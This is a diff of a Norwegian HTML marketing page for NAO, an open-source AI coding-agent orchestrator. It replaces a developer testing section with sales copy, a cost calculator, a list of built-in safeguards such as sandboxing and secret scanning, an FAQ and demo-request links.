-            <tr>
-              <td>audit verify</td>
-              <td>Kontrollerer at auditloggen ikke er endret</td>
-            </tr>
-          </table>
-        </section>
-
-        <section id="testing">
-          <h2 class="section-title">Testing</h2>
-          <pre class="codeblock">
-pnpm run lint && pnpm run format:check && pnpm run typecheck && pnpm run test && pnpm run build</pre>
-          <p class="lede" style="margin-bottom: 0">
-            På main: 717 tester i 52 filer, 687 bestått og 30 hoppet over. De som hoppes over,
-            krever ekte leverandør-CLI-er, Docker, en ekte gitleaks-binær eller betalte kall.
-            Linjedekningen i <code>src/</code> er 91,44&nbsp;%, og CI feiler under 85&nbsp;%.
+          <div class="etter">
+            <p>Se hvordan det blir med deres egne regler og oppgaver.</p>
             <a
-              href="https://github.com/noktohq/nokto-agent-orchestrator/actions/workflows/ci.yml?query=branch%3Amain"
-              >CI</a
-            >
-            kjører lint, formatering, typekontroll, tester med dekningskrav, build, kontrakttest mot
-            låste versjoner av claude og codex, sandbox-tester mot ekte Docker,
-            produksjonsavhengighetssjekk og hemmelighetsskanning på hver push til main og hver pull
-            request. Worktree-testene bruker ekte midlertidige Git-repositorier. CLI og MCP testes
-            ende til ende mot falske agenter og en falsk GitHub. Den ordinære CI-en gjør ingen
-            betalte kall, og v2.1.0 er ikke kjørt ende til ende med ekte modellkall.
-            <a href="https://github.com/noktohq/nokto-agent-orchestrator/blob/v2.1.0/TESTRAPPORT.md"
-              >Testrapporten</a
-            >
-            viser kommandoer, resultater og hva som ikke er testet.
-          </p>
-        </section>
-
-        <footer>
-          <div class="cmd"><span class="prompt"></span>echo $?</div>
-          <div class="exit">0</div>
-          <div class="meta">
-            MIT © 2026 Nokto — <a href="https://nokto.no">nokto.no</a><br />
-            <a href="https://github.com/noktohq/nokto-agent-orchestrator"
-              >github.com/noktohq/nokto-agent-orchestrator</a
-            ><br />
-            <a href="https://github.com/noktohq/nokto-agent-orchestrator/releases/tag/v2.1.0"
-              >Offisiell release v2.1.0</a
-            ><br />
-            <span class="prompt"></span>git clone
-            https://github.com/noktohq/nokto-agent-orchestrator.git<span class="caret"></span>
+              class="btn"
+              href="https://nokto.no/kontakt/?tjeneste=ai-automatisering&amp;fra=nao-eksempel#kontaktForm"
+              >Be om demo<svg viewBox="0 0 24 24" aria-hidden="true">
+                <path d="M5 12h14M12 5l7 7-7 7" /></svg
+            ></a>
           </div>
-        </footer>
-      </main>
-    </div>
+        </div>
+      </section>
+
+      <section id="verdi">
+        <div class="wrap verdi">
+          <div>
+            <h2>Hva koster <em class="script">rutinearbeidet</em> dere i dag?</h2>
+            <ul class="gevinst">
+              <li>
+                <h3>Flere oppgaver på rad</h3>
+                <p>
+                  Legg oppgavene i kø. NAO tar dem etter hverandre, og dere får ett forslag per
+                  oppgave.
+                </p>
+              </li>
+              <li>
+                <h3>Et ferdig beslutningsgrunnlag</h3>
+                <p>
+                  Hvert forslag kommer med plan, funn fra kontrollen og testresultater. Den som
+                  godkjenner, begynner ikke på null.
+                </p>
+              </li>
+              <li>
+                <h3>Et tak på AI-kostnaden</h3>
+                <p>
+                  Dere setter en grense per oppgave og for hele køen. Når den er nådd, startes ingen
+                  nye AI-kall.
+                </p>
+              </li>
+            </ul>
+          </div>
+          <div class="regn" data-regn hidden>
+            <h3>Regn med deres egne tall</h3>
+            <div class="felt">
+              <label for="r-antall">Utviklere</label
+              ><input
+                id="r-antall"
+                type="number"
+                inputmode="numeric"
+                min="1"
+                max="1000"
+                step="1"
+                value="3"
+                required
+              />
+            </div>
+            <div class="felt">
+              <label for="r-timer">Timer med rutinearbeid per utvikler i uka</label
+              ><input
+                id="r-timer"
+                type="number"
+                inputmode="decimal"
+                min="0.5"
+                max="60"
+                step="0.5"
+                value="5"
+                required
+              />
+            </div>
+            <div class="felt">
+              <label for="r-kost">Kostnad per time i kroner</label
+              ><input
+                id="r-kost"
+                type="number"
+                inputmode="numeric"
+                min="1"
+                max="10000"
+                step="1"
+                value="900"
+                required
+              />
+            </div>
+            <output for="r-antall r-timer r-kost"
+              >Rutinearbeidet koster dere i dag<span class="sum">621 000 kr i året</span></output
+            >
+            <p class="liten">
+              <span data-time></span> Tallene i feltene er eksempler. Regnet med 46 arbeidsuker.
+            </p>
+            <p class="liten">
+              Hvor mye NAO kan ta over, avhenger av oppgavene og kan ikke loves på forhånd. AI-bruk
+              og tiden dere bruker på å godkjenne, kommer i tillegg.
+            </p>
+            <a
+              class="btn"
+              href="https://nokto.no/kontakt/?tjeneste=ai-automatisering&amp;fra=nao-kalkulator#kontaktForm"
+              >Be om demo<svg viewBox="0 0 24 24" aria-hidden="true">
+                <path d="M5 12h14M12 5l7 7-7 7" /></svg
+            ></a>
+          </div>
+        </div>
+      </section>
+
+      <section class="raised" id="tjenester">
+        <div class="wrap">
+          <div class="fastlonn">
+            <span class="kode" aria-hidden="true">&lt;/&gt;</span>
+            <h2>
+              Den dyreste integrasjonen i bedriften din har kanskje
+              <em class="script">fastlønn</em>.
+            </h2>
+            <p>Et menneske som kopierer data mellom to systemer dere allerede betaler for.</p>
+            <p class="lofte">Jeg bygger koblingen som mangler.</p>
+            <a
+              class="btn"
+              href="https://nokto.no/kontakt/?tjeneste=integrasjoner&amp;fra=nao-integrasjon#kontaktForm"
+              >Be om demo<svg viewBox="0 0 24 24" aria-hidden="true">
+                <path d="M5 12h14M12 5l7 7-7 7" /></svg
+            ></a>
+          </div>
+          <ul class="tjenester">
+            <li>
+              <h3>Implementering</h3>
+              <p>NAO settes opp hos dere og tilpasses reglene deres.</p>
+              <ul>
+                <li>Oppsett på maskinen dere velger</li>
+                <li>Hva <span class="hel">AI-en</span> får endre, og hva som er stengt</li>
+                <li>Testene som må bestå</li>
+              </ul>
+            </li>
+            <li>
+              <h3>Integrasjon</h3>
+              <p>Systemene dere allerede bruker, kobles sammen.</p>
+              <ul>
+                <li>Lager, ordre, betaling og regnskap</li>
+                <li>NAO mot GitHub og testene deres</li>
+                <li>Loggen inn i overvåkingen dere har</li>
+              </ul>
+            </li>
+            <li>
+              <h3>Løpende oppfølging</h3>
+              <p>Drift og videreutvikling avtales for seg, når dere trenger det.</p>
+              <ul>
+                <li>Nye versjoner</li>
+                <li>Justering av regler og kostnadsgrenser</li>
+                <li>Hjelp når en oppgave stopper</li>
+              </ul>
+            </li>
+          </ul>
+          <p class="pris">
+            Omfang og fast pris avtales skriftlig før oppstart. Dere snakker direkte med den som
+            bygger.
+          </p>
+        </div>
+      </section>
+
+      <section id="sikkerhet">
+        <div class="wrap">
+          <div class="innledning">
+            <h2>Dette slipper <em class="script">ikke</em> gjennom.</h2>
+            <p>
+              Grensene ligger i programmet, ikke i en instruks til <span class="hel">AI-en</span>.
+              De gjelder uansett hva <span class="hel">AI-en</span> svarer, og de er på fra start.
+            </p>
+          </div>
+          <ul class="stopper">
+            <li>
+              <svg viewBox="0 0 24 24" aria-hidden="true">
+                <circle cx="12" cy="12" r="9.5" />
+                <path d="M7.5 12h9" />
+              </svg>
+              <div>
+                <h3>Endringer utenfor området</h3>
+                <p>
+                  Rører <span class="hel">AI-en</span> noe dere ikke har åpnet, stopper oppgaven.
+                  Forsøket legges til side som bevis.
+                </p>
+              </div>
+            </li>
+            <li>
+              <svg viewBox="0 0 24 24" aria-hidden="true">
+                <circle cx="12" cy="12" r="9.5" />
+                <path d="M7.5 12h9" />
+              </svg>
+              <div>
+                <h3>Passord og nøkler i koden</h3>
+                <p>Finner skanningen en nøkkel, stopper oppgaven før koden sendes til GitHub.</p>
+              </div>
+            </li>
+            <li>
+              <svg viewBox="0 0 24 24" aria-hidden="true">
+                <circle cx="12" cy="12" r="9.5" />
+                <path d="M7.5 12h9" />
+              </svg>
+              <div>
+                <h3>Kode uten uavhengig kontroll</h3>
+                <p>
+                  <span class="hel">AI-en</span> får ikke godkjenne sitt eget arbeid. En annen AI må
+                  ha kontrollert det.
+                </p>
+              </div>
+            </li>
+            <li>
+              <svg viewBox="0 0 24 24" aria-hidden="true">
+                <circle cx="12" cy="12" r="9.5" />
+                <path d="M7.5 12h9" />
+              </svg>
+              <div>
+                <h3>Kode som ikke består testene</h3>
+                <p>
+                  Feilen går tilbake til <span class="hel">AI-en</span>. Er forsøkene brukt opp,
+                  stopper oppgaven.
+                </p>
+              </div>
+            </li>
+            <li>
+              <svg viewBox="0 0 24 24" aria-hidden="true">
+                <circle cx="12" cy="12" r="9.5" />
+                <path d="M7.5 12h9" />
+              </svg>
+              <div>
+                <h3>Endringer rett i hovedversjonen</h3>
+                <p>NAO leverer forslag ved siden av. Hovedversjonen er stengt for den.</p>
+              </div>
+            </li>
+            <li>
+              <svg viewBox="0 0 24 24" aria-hidden="true">
+                <circle cx="12" cy="12" r="9.5" />
+                <path d="M7.5 12h9" />
+              </svg>
+              <div>
+                <h3>Forsøk på å nå andre systemer</h3>
+                <p>
+                  <span class="hel">AI-en</span> arbeider i et lukket miljø og når bare adresser på
+                  en godkjent liste.
+                </p>
+              </div>
+            </li>
+          </ul>
+          <div class="aapent">
+            <div>
+              <h3>Dette kan ingen love dere</h3>
+              <ul>
+                <li>
+                  <strong>At koden er feilfri.</strong> Kontrollen viser det testene deres dekker,
+                  og AI kan ta feil.
+                </li>
+                <li>
+                  <strong>At alle hemmeligheter blir funnet.</strong> Skanningen kjenner bare
+                  formatene den er laget for.
+                </li>
+                <li>
+                  <strong>At kostnadstaket er helt tett.</strong> Noen AI-leverandører oppgir ikke
+                  prisen per kall. Da må dere legge inn et anslag, ellers teller kallet ikke med.
+                </li>
+              </ul>
+            </div>
+            <div>
+              <h3>Status for versjon 2.1.0</h3>
+              <ul>
+                <li>
+                  <strong>687 automatiske tester består, og ingen feiler.</strong> 30 til krever
+                  eget oppsett. 29 av dem er kjørt for seg og bestått.
+                </li>
+                <li>
+                  <strong>Hele flyten er testet med simulerte AI-svar</strong> i det lukkede
+                  miljøet, fra oppgave til ferdig forslag.
+                </li>
+                <li>
+                  <strong>Hele flyten med ekte AI-modeller er ikke kjørt ennå.</strong> Begynn
+                  derfor med en avgrenset oppgave.
+                </li>
+              </ul>
+              <p><a href="utviklere/#bevis">Se testene bak hver påstand</a></p>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <section class="paper" id="sporsmal">
+        <div class="wrap sporsmal">
+          <h2>Det dere bør <em class="script">spørre</em> om.</h2>
+          <div>
+            <details>
+              <summary>
+                Kan <span class="hel">AI-en</span> ta i bruk kode uten at vi vet det?
+              </summary>
+              <p>
+                Nei. NAO legger fram et forslag og stopper der. Den har ingen funksjon for å
+                godkjenne eller ta endringen i bruk.
+              </p>
+              <p>
+                Før en oppgave starter, kontrollerer NAO at prosjektet deres krever godkjenning fra
+                et menneske. Kravet kan bare slås av med vilje, og det loggføres.
+              </p>
+            </details>
+            <details>
+              <summary>Hvem får se koden vår?</summary>
+              <p>
+                NAO kjører på en maskin dere velger. Koden <span class="hel">AI-en</span> trenger
+                for å løse oppgaven, sendes til AI-leverandøren, på deres egen avtale med dem.
+              </p>
+              <p>
+                <span class="hel">AI-en</span> kan også lese andre filer i prosjektet. Ligger det
+                passord der, kan de nå leverandøren. Rydd dem ut før oppstart.
+              </p>
+            </details>
+            <details>
+              <summary>Hva koster det?</summary>
+              <p>
+                Programvaren er gratis og åpen. Dere betaler for implementering, integrasjon og
+                oppfølging til en fast pris som avtales før oppstart. AI-bruken betaler dere direkte
+                til leverandørene.
+              </p>
+            </details>
+            <details>
+              <summary>Hvem eier koden?</summary>
+              <p>
+                Koden ligger i deres eget GitHub-prosjekt hele veien. Lisensen til NAO gir ikke
+                NOKTO noen rettigheter til den.
+              </p>
+            </details>
+            <details>
+              <summary>Blir vi låst til NOKTO?</summary>
+              <p>
+                Nei. NAO er åpen kildekode med MIT-lisens. Dere kan bruke den, endre den og drifte
+                den selv, også uten NOKTO.
+              </p>
+              <p>
+                I dag trenger den Claude fra Anthropic, og i tillegg OpenAI Codex eller Google
+                Gemini til den uavhengige kontrollen.
+              </p>
+            </details>
+            <details>
+              <summary>Erstatter det utviklerne våre?</summary>
+              <p>
+                Nei. Noen må beskrive oppgaven, vurdere resultatet og godkjenne. NAO gjør arbeidet
+                imellom.
+              </p>
+            </details>
+            <details>
+              <summary>Hva må vi ha på plass?</summary>
+              <p>
+                Kode på GitHub, automatiske tester og en Linux-maskin med Docker. Testene må kunne
+                kjøres med Node.js eller Python.
+              </p>
+              <p>Mangler dere noe av dette, kan det tas med i implementeringen.</p>
+            </details>
+          </div>
+        </div>
+      </section>
+
+      <section class="slutt">
+        <div class="wrap">
+          <div>
+            <h2>
+              Ta med en oppgave. Se hvor <span class="hel">AI-en</span>
+              <em class="script">stopper</em>.
+            </h2>
+            <a
+              class="btn"
+              href="https://nokto.no/kontakt/?tjeneste=ai-automatisering&amp;fra=nao-slutt#kontaktForm"
+              >Be om demo<svg viewBox="0 0 24 24" aria-hidden="true">
+                <path d="M5 12h14M12 5l7 7-7 7" /></svg
+            ></a>
+            <p class="direkte">
+              Eller ring Edin Nokto på <a href="tel:+4792983443">929&nbsp;83&nbsp;443</a>.
+            </p>
+          </div>
+          <ol class="videre">
+            <li>
+              <strong>Skriv kort hva dere vil bruke AI til.</strong> Navn, e-post og noen setninger
+              er nok.
+            </li>
+            <li><strong>Dere får svar innen én virkedag.</strong> Fra den som bygger systemet.</li>
+            <li>
+              <strong>Omfang og fast pris avtales skriftlig.</strong> Ingenting starter før det er
+              på plass.
+            </li>
+          </ol>
+        </div>
+      </section>
+    </main>
+    <footer class="bunn">
+      <div class="wrap">
+        <p>
+          NOKTO, org.nr. 929&nbsp;345&nbsp;029. Siden bruker ingen informasjonskapsler og ingen
+          sporing.
+        </p>
+        <ul>
+          <li><a href="utviklere/">For utviklere</a></li>
+          <li><a href="https://github.com/noktohq/nokto-agent-orchestrator">GitHub</a></li>
+          <li><a href="https://nokto.no/">nokto.no</a></li>
+          <li><a href="https://nokto.no/personvern/">Personvern</a></li>
+        </ul>
+      </div>
+    </footer>
+    <script src="assets/site.js?v=7312832f" defer></script>
   </body>
 </html>
